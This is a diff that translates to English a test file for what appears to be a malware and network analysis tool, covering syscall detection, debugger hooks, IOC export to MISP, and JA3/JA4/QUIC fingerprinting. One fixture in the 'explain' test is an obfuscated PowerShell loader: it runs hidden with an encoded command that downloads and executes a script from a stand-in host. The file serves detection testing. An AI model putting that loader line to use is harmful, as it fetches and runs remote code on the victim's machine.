@@ -1,5 +1,5 @@
-// Comportement et réseau (2.4) : appels système directs (tables officielles), scripts d'observation (Frida, GDB, LLDB),
-// explication en clair, export MISP, empreintes TLS (JA3, JA3S, JA4 ; vecteurs publiés) et QUIC (RFC 9001).
+// Behavior and network (2.4): direct system calls (official tables), observation scripts (Frida, GDB, LLDB),
+// plain-language explanation, MISP export, TLS fingerprints (JA3, JA3S, JA4; published vectors) and QUIC (RFC 9001).
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
 import { createHash } from 'node:crypto';
@@ -10,25 +10,25 @@ import { parseHello, ja3, ja4, quicInitialKeys, quicInitial, cryptoFrames, isGre
 
 const hex = (s: string) => Buffer.from(s.replace(/\s/g, ''), 'hex');
 
-test('syscalls : x86-64, arm64 et MIPS o32 nommés d’après les tables du noyau', async () => {
+test('syscalls: x86-64, arm64 and MIPS o32 named from the kernel tables', async () => {
   // mov eax, 59 ; syscall (execve) ; xor eax, eax ; syscall (read) ; ret
   const x64 = await data('syscalls', { target: put('sys/x64.elf', elf64(62, hex('b83b000000 0f05 31c0 0f05 c3'), { syms: { main: 0 } })) });
-  assert.match(x64.systeme, /Linux x86-64/);
-  const names = x64.liste.map((r: any) => `${r.appel}=${r.numero}`).sort();
+  assert.match(x64.system, /Linux x86-64/);
+  const names = x64.list.map((r: any) => `${r.call}=${r.number}`).sort();
   assert.deepEqual(names, ['execve=59', 'read=0']);
-  assert.ok(x64.a_surveiller.some((s: string) => s.startsWith('execve')));
+  assert.ok(x64.to_watch.some((s: string) => s.startsWith('execve')));
   // mov x8, #221 ; svc #0 ; ret
   const a64 = await data('syscalls', { target: put('sys/a64.elf', elf64(183, hex('a81b80d2 010000d4 c0035fd6'), { syms: { main: 0 } })) });
-  assert.deepEqual(a64.liste.map((r: any) => `${r.appel}=${r.numero}`), ['execve=221']);
-  // li v0, 4011 ; syscall ; jr ra ; nop (o32 : numéros à partir de 4000)
+  assert.deepEqual(a64.list.map((r: any) => `${r.call}=${r.number}`), ['execve=221']);
+  // li v0, 4011 ; syscall ; jr ra ; nop (o32: numbers from 4000)
   const mips = await data('syscalls', { target: put('sys/mips.elf', elf32([{ name: '.text', addr: 0x1000, data: hex('ab0f0224 0c000000 0800e003 00000000'), x: true }], { machine: 8, type: 2, syms: { main: 0x1000 } })) });
-  assert.deepEqual(mips.liste.map((r: any) => `${r.appel}=${r.numero}`), ['execve=4011']);
-  // Sans appel direct : dit, pas inventé
+  assert.deepEqual(mips.list.map((r: any) => `${r.call}=${r.number}`), ['execve=4011']);
+  // Without a direct call: stated, not invented
   const none = await data('syscalls', { target: put('sys/none.elf', elf64(62, hex('31c0c3'), { syms: { main: 0 } })) });
-  assert.match(String(none.appels), /aucun appel système direct/);
+  assert.match(String(none.calls), /no direct system call/);
 });
 
-test('hooks : Frida, GDB et LLDB pour le natif, Frida pour les méthodes Java, écriture sans écrasement', async () => {
+test('hooks: Frida, GDB and LLDB for native code, Frida for Java methods, writing without overwriting', async () => {
   const f = put('hooks/prog.elf', elf64(62, hex('b83b000000 0f05 c3 31c0 c3'), { syms: { main: 0, helper: 8 } }));
   const fr = await text('hooks', { target: f, at: ['main', 'helper'] });
   assert.match(fr, /Interceptor\.attach/); assert.match(fr, /main/); assert.match(fr, /helper/);
@@ -39,36 +39,36 @@ test('hooks : Frida, GDB et LLDB pour le natif, Frida pour les méthodes Java, �
   assert.match(jv, /Java\.perform/); assert.match(jv, /hook\("com\.demo\.Net", "send", \["java\.lang\.String","int","\[B"\]\)/);
   await assert.rejects(() => data('hooks', { target: dex, at: ['com.demo.Net'], format: 'gdb' }), /Frida/);
   const out = join(home, 'hooks-out.js'), w = await data('hooks', { target: f, at: ['main'], out });
-  assert.equal(w.fonctions, 1); assert.ok(existsSync(out)); assert.match(readFileSync(out, 'utf8'), /Interceptor/);
-  await assert.rejects(() => data('hooks', { target: f, at: ['main'], out }), /existe déjà/);
+  assert.equal(w.functions, 1); assert.ok(existsSync(out)); assert.match(readFileSync(out, 'utf8'), /Interceptor/);
+  await assert.rejects(() => data('hooks', { target: f, at: ['main'], out }), /already exists/);
 });
 
-test('explain : niveau d’attention en mots simples, avec ses raisons', async () => {
+test('explain: level of concern in plain words, with its reasons', async () => {
   const loader = put('explain/loader.ps1', "$a = 'pow' + 'ers' + 'hell'\n& $a -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AcwB0AGEAZwBlADMALgBlAHgAYQBtAHAAbABlAC4AdABvAHAALwBwAC4AcABzADEAJwApAA==\n");
   const e = await data('explain', { target: loader });
-  assert.notEqual(e.niveau, 'faible', JSON.stringify(e));
-  assert.ok(e.indices.length > 0);
-  const plain = await data('explain', { target: put('explain/notes.txt', 'Liste de courses : pain, lait, oeufs.\n') });
-  assert.equal(plain.niveau, 'faible');
+  assert.notEqual(e.level, 'low', JSON.stringify(e));
+  assert.ok(e.signals.length > 0);
+  const plain = await data('explain', { target: put('explain/notes.txt', 'Shopping list: bread, milk, eggs.\n') });
+  assert.equal(plain.level, 'low');
 });
 
-test('iocs : export MISP (types, to_ids, empreintes du fichier) et domaines de pays délégués seulement', async () => {
+test('iocs: MISP export (types, to_ids, file hashes) and delegated country domains only', async () => {
   const f = put('iocs/sample.txt', 'connect http://update.evil-shop.de/a.php then 45.155.205.233:8443 ; mutex Global\\RvxMtx ; pay bc1qar0srrr7xfkvy5l643lydnw9re59gtzzwf5mdq ; CVE-2024-3094 ; junk S8G.xt\n');
   const t = JSON.parse((await call('iocs', { target: f, format: 'misp' })).text), ev = t.Event, by = (ty: string) => ev.Attribute.filter((a: any) => a.type === ty);
   assert.equal(ev.published, false); assert.equal(ev.distribution, '0'); assert.match(ev.info, /sample\.txt/);
   assert.equal(by('url')[0].value, 'http://update.evil-shop.de/a.php'); assert.equal(by('url')[0].to_ids, true);
   assert.equal(by('ip-dst|port')[0].value, '45.155.205.233|8443');
-  assert.equal(by('mutex')[0].value, 'Global\\RvxMtx', 'nom sans espace finale');
+  assert.equal(by('mutex')[0].value, 'Global\\RvxMtx', 'name without a trailing space');
   const tbl = await data('iocs', { target: f });
-  assert.ok(Object.values(tbl).filter(Array.isArray).flat().every((q: any) => q.occurrences === 1), 'chaque valeur présente une fois, comptée une fois');
+  assert.ok(Object.values(tbl).filter(Array.isArray).flat().every((q: any) => q.occurrences === 1), 'each value present once, counted once');
   assert.equal(by('vulnerability')[0].value, 'CVE-2024-3094'); assert.equal(by('vulnerability')[0].to_ids, false);
   assert.match(by('filename|sha256')[0].value, /^sample\.txt\|[0-9a-f]{64}$/);
   assert.ok(ev.Attribute.every((a: any) => /^[0-9a-f-]{36}$/.test(a.uuid) && a.comment));
-  const doms = (await data('iocs', { target: f })).domaine?.map((q: any) => q.valeur) ?? [];
+  const doms = (await data('iocs', { target: f })).domain?.map((q: any) => q.value) ?? [];
   assert.ok(doms.includes('update.evil-shop.de') && !doms.some((d: string) => /\.xt$/i.test(d)), JSON.stringify(doms));
 });
 
-// ───── TLS : vecteurs publiés (spécification JA4 de FoxIO, README de JA3) ─────
+// ───── TLS: published vectors (FoxIO JA4 specification, JA3 README) ─────
 const ext = (t: number, body: Buffer) => cat(u16b(t), u16b(body.length), body);
 const list16 = (l: number[]) => { const b = Buffer.concat(l.map(u16b)); return cat(u16b(b.length), b); };
 function hello(type: 1 | 2, o: { legacy?: number; ciphers: number[]; exts: Buffer[] }): Buffer {
@@ -82,7 +82,7 @@ const SIGS = [0x0403, 0x0804, 0x0401, 0x0503, 0x0805, 0x0501, 0x0806, 0x0601];
 const extBody = (t: number) => (t === 0 ? cat(u16b(14), [0], u16b(11), 'example.com') : t === 0x10 ? cat(u16b(3), [2], 'h2') : t === 0x2b ? Buffer.from([4, 0x03, 0x04, 0x03, 0x03]) : t === 0x0d ? list16(SIGS) : t === 0x0a ? list16([0x001d, 0x0017]) : t === 0x0b ? Buffer.from([1, 0]) : Buffer.alloc(0));
 const SPEC_HELLO = hello(1, { ciphers: [0x0a0a, ...CIPHERS], exts: [ext(0x1a1a, Buffer.alloc(0)), ...ORDER.map((t) => ext(t, extBody(t)))] });
 
-test('JA4 et JA3 : exemples de leurs spécifications, GREASE ignoré, règles de l’ALPN', () => {
+test('JA4 and JA3: examples from their specifications, GREASE ignored, ALPN rules', () => {
   assert.ok(isGrease(0x0a0a) && isGrease(0xfafa) && !isGrease(0x0a1a) && !isGrease(0x1301));
   const h = parseHello(SPEC_HELLO)!, r = ja4(h);
   assert.equal(r.ja4, 't13d1516h2_8daaf6152771_e5627efa2ab1');
@@ -97,7 +97,7 @@ test('JA4 et JA3 : exemples de leurs spécifications, GREASE ignoré, règles de
   assert.equal(j.text, s); assert.equal(j.hash, 'ada70206e40642a3e4461f35503241d5');
 });
 
-// Capture : ClientHello coupé en deux segments TCP arrivés dans le désordre, ServerHello ; un Initial QUIC (RFC 9001 A.2)
+// Capture: ClientHello split into two TCP segments arriving out of order, ServerHello; a QUIC Initial (RFC 9001 A.2)
 const RFC9001_CLIENT_INITIAL = `c000000001088394c8f03e5157080000449e7b9aec34d1b1c98dd7689fb8ec11d242b123dc9bd8bab936b47d92ec356c0bab7df5976d27cd449f63300099f3991c260ec4c60d17b31f8429157bb35a12
 82a643a8d2262cad67500cadb8e7378c8eb7539ec4d4905fed1bee1fc8aafba17c750e2c7ace01e6005f80fcb7df621230c83711b39343fa028cea7f7fb5ff89eac2308249a02252155e2347b63d58c5
 457afd84d05dfffdb20392844ae812154682e9cf012f9021a6f0be17ddd0c2084dce25ff9b06cde535d0f920a2db1bf362c23e596d11a4f5a6cf3948838a3aec4e15daf8500a6ef69ec4e3feb6b1d98e
@@ -118,7 +118,7 @@ const tcp = (src: string, sp: number, dst: string, dp: number, seq: number, pl: 
 const udp = (src: string, sp: number, dst: string, dp: number, pl: Buffer) => cat(Buffer.alloc(12, 1), [8, 0], [0x45, 0], u16b(28 + pl.length), u16b(0), u16b(0), [64, 17], u16b(0), ip4(src), ip4(dst), u16b(sp), u16b(dp), u16b(8 + pl.length), u16b(0), pl);
 const pcap = (pkts: Buffer[]) => cat(u32(0xa1b2c3d4), u16(2), u16(4), u32(0), u32(0), u32(65535), u32(1), ...pkts.flatMap((p, i) => [u32(1700000000 + i), u32(0), u32(p.length), u32(p.length), p]));
 
-test('QUIC : clés et déchiffrement d’un Initial selon la RFC 9001 (annexe A)', () => {
+test('QUIC: keys and decryption of an Initial according to RFC 9001 (appendix A)', () => {
   const k = quicInitialKeys(hex('8394c8f03e515708'))!;
   assert.equal(k.key.toString('hex'), '1f369613dd76d5467730efcbe3b1a22d'); assert.equal(k.iv.toString('hex'), 'fa044b2f42a3fd3b46fb255c'); assert.equal(k.hp.toString('hex'), '9f50449e04a0e810283a1e9933adedd2');
   const s = quicInitialKeys(hex('8394c8f03e515708'), 1, true)!;
@@ -128,40 +128,40 @@ test('QUIC : clés et déchiffrement d’un Initial selon la RFC 9001 (annexe A)
   assert.equal(q.payload!.subarray(0, 8).toString('hex'), '060040f1010000ed');
   const h = parseHello(cryptoFrames(q.payload!)[0].data)!;
   assert.equal(h.sni, 'example.com'); assert.equal(ja4(h, 'q').ja4.slice(0, 10), 'q13d0211an');
-  // Une altération du paquet fait échouer l'authentification : rien d'inventé
+  // Tampering with the packet makes the authentication fail: nothing invented
   const bad = hex(RFC9001_CLIENT_INITIAL); bad[100] ^= 1;
   assert.equal(quicInitial(bad, (d, v) => quicInitialKeys(d, v))!.payload, null);
 });
 
-test('pcap view=tls : poignée de main réassemblée (segments dans le désordre), JA3/JA3S/JA4, QUIC « q », lectures incomplètes dites', async () => {
+test('pcap view=tls: handshake reassembled (out-of-order segments), JA3/JA3S/JA4, QUIC “q”, incomplete reads stated', async () => {
   const rec = (m: Buffer) => cat([0x16, 3, 1], u16b(m.length), m), ch = rec(SPEC_HELLO);
   const sh = rec(hello(2, { ciphers: [0x1301], exts: [ext(0x2b, u16b(0x0304)), ext(0x33, cat(u16b(0x1d), u16b(32), Buffer.alloc(32, 3)))] }));
   const bad = hex(RFC9001_CLIENT_INITIAL); bad[300] ^= 0xff;
-  // SMTP avec STARTTLS : dialogue en clair, puis la poignée de main sur la même connexion
+  // SMTP with STARTTLS: plaintext dialogue, then the handshake on the same connection
   const smtpC = Buffer.concat([Buffer.from('EHLO client.example\r\nSTARTTLS\r\n'), ch]), smtpS = Buffer.concat([Buffer.from('220 mx.example ESMTP\r\n250-mx.example\r\n250 STARTTLS\r\n220 2.0.0 Ready to start TLS\r\n'), sh]);
   const p = put('net/tls.pcap', pcap([
     tcp('10.0.0.1', 50000, '10.0.0.2', 443, 1000 + 100, ch.subarray(100)), tcp('10.0.0.1', 50000, '10.0.0.2', 443, 1000, ch.subarray(0, 100)),
     tcp('10.0.0.2', 443, '10.0.0.1', 50000, 5000, sh),
     udp('10.0.0.1', 51000, '10.0.0.3', 443, hex(RFC9001_CLIENT_INITIAL)), udp('10.0.0.1', 52000, '10.0.0.4', 443, bad),
     tcp('10.0.0.1', 50001, '10.0.0.5', 25, 7000, smtpC), tcp('10.0.0.5', 25, '10.0.0.1', 50001, 9000, smtpS),
-    // ClientHello dont le second segment manque dans la capture
+    // ClientHello whose second segment is missing from the capture
     tcp('10.0.0.1', 50002, '10.0.0.6', 443, 3000, ch.subarray(0, 100)),
   ]));
   const rows = await data('pcap', { target: p, view: 'tls', raw: true });
-  const t = rows.find((r: any) => !r.transport), q = rows.find((r: any) => r.transport === 'QUIC v1'), st = rows.find((r: any) => r.transport === 'TLS après STARTTLS');
+  const t = rows.find((r: any) => !r.transport), q = rows.find((r: any) => r.transport === 'QUIC v1'), st = rows.find((r: any) => r.transport === 'TLS after STARTTLS');
   assert.equal(rows.length, 3);
-  assert.equal(st.serveur, '10.0.0.5:25'); assert.equal(st.ja4, 't13d1516h2_8daaf6152771_e5627efa2ab1'); assert.equal(st.ja3s_chaine, '771,4865,43-51');
+  assert.equal(st.server, '10.0.0.5:25'); assert.equal(st.ja4, 't13d1516h2_8daaf6152771_e5627efa2ab1'); assert.equal(st.ja3s_string, '771,4865,43-51');
   assert.equal(t.ja4, 't13d1516h2_8daaf6152771_e5627efa2ab1'); assert.equal(t.sni, 'example.com'); assert.equal(t.alpn, 'h2');
   assert.equal(t.version, 'TLS 1.3'); assert.equal(t.suite, 'TLS_AES_128_GCM_SHA256');
-  assert.equal(t.ja3s, createHash('md5').update('771,4865,43-51').digest('hex')); assert.equal(t.ja3s_chaine, '771,4865,43-51');
-  assert.equal(t.ja3, createHash('md5').update(t.ja3_chaine).digest('hex'));
+  assert.equal(t.ja3s, createHash('md5').update('771,4865,43-51').digest('hex')); assert.equal(t.ja3s_string, '771,4865,43-51');
+  assert.equal(t.ja3, createHash('md5').update(t.ja3_string).digest('hex'));
   assert.equal(q.transport, 'QUIC v1'); assert.equal(q.sni, 'example.com'); assert.match(q.ja4, /^q13d0211an_[0-9a-f]{12}_[0-9a-f]{12}$/); assert.equal(q.ja3, undefined);
   const r = await call('pcap', { target: p, view: 'tls' });
-  // group=true : une ligne par empreinte, connexions réunies (le même ClientHello en TLS direct et après STARTTLS)
+  // group=true: one line per fingerprint, connections merged (the same ClientHello in direct TLS and after STARTTLS)
   const gr = await data('pcap', { target: p, view: 'tls', group: true });
   assert.equal(gr.length, 2);
-  assert.deepEqual([gr[0].ja4, gr[0].connexions, gr[0].transport, gr[0].serveurs], ['t13d1516h2_8daaf6152771_e5627efa2ab1', 2, 'TLS, TLS après STARTTLS', 2]);
-  assert.equal(gr[0].ja3, t.ja3, 'même ClientHello, même JA3 : une seule valeur');
-  // Le QUIC altéré et le ClientHello tronqué : comptés, dits
-  assert.ok(r.limits.some((l: string) => /^2 connexion\(s\) au ClientHello incomplet/.test(l)), JSON.stringify(r.limits));
+  assert.deepEqual([gr[0].ja4, gr[0].connections, gr[0].transport, gr[0].servers], ['t13d1516h2_8daaf6152771_e5627efa2ab1', 2, 'TLS, TLS after STARTTLS', 2]);
+  assert.equal(gr[0].ja3, t.ja3, 'same ClientHello, same JA3: a single value');
+  // The tampered QUIC and the truncated ClientHello: counted, stated
+  assert.ok(r.limits.some((l: string) => /^2 connections with an incomplete ClientHello/.test(l)), JSON.stringify(r.limits));
 });
